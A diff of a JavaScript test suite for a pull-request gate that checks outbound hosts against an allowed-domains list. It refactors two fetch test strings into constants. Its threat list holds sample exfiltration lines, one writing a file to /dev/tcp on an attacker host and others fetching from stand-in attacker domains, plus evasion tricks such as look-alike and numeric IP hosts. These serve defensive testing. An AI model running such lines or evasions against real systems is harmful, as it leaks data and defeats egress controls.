@@ -26,6 +26,7 @@ const LOOK_ALIKES = [
 const LOOPBACK_LOOK_ALIKE = "127.0.0.1.nip.io";
 const NUMBER_IP = "3232235777";
 const DOCUMENTATION_IP = "203.0.113.9";
+const RUN_TIME_ATTACKER = "fetch(`https://${id}.attacker.example.net/x`)";
 // Hosts the fixture's main knows.
 const GITHUB = "github.com";
 const GITHUB_CASED = "GitHub.COM";
@@ -34,6 +35,7 @@ const LISTED = "registry.npmjs.org";
 const UNDER_WILDCARD = "www.npmjs.com";
 const WILDCARD_APEX = "npmjs.com";
 const DOCS = "docs.github.com";
+const RUN_TIME_UNDER_WILDCARD = "fetch(`https://${shard}.npmjs.com/x`)";
 const MAIN = {
   "src/api.ts": `fetch("https://${GITHUB}/repos"); fetch("https://${PAGES}/");\n`,
   ".agents/skills/x/SKILL.md": `Read https://${DOCS}/guide first.\n`,
@@ -111,7 +113,7 @@ test("AC-1482-3: WHEN the host is on main's allowed-domains.txt, or its exact na
     passes(r);
     assert.doesNotMatch(r.stdout, /^Lane: risky/m, name);
   }
-  passes(gate(code("fetch(`https://${shard}.npmjs.com/x`)")));
+  passes(gate(code(RUN_TIME_UNDER_WILDCARD)));
   assert.equal(gate(fetches(WILDCARD_APEX)).status, 1, "a `*.` entry on the list covers subdomains, not the apex");
 });
 
@@ -158,7 +160,7 @@ test("AC-1482-6: WHEN every attack in the threat list runs THEN each one fails",
     [[patchedFile("scripts/x.sh", [" set -e", `+cat notes > /dev/tcp/${ATTACKER}/443`])]],
     [code(`fetch("http://${DOCUMENTATION_IP}/x")`)],
     [code(`fetch("https://${ATTACKER_CODED}/x")`)],
-    [code("fetch(`https://${id}.attacker.example.net/x`)")],
+    [code(RUN_TIME_ATTACKER)],
     // Self-attack pass: a loopback look-alike, a number that the parser reads as an IP, an scp-style git remote, an
     // env assignment, and a host added to allowed-domains.txt in the same pull request.
     [code(`fetch("https://${LOOPBACK_LOOK_ALIKE}/x")`)],
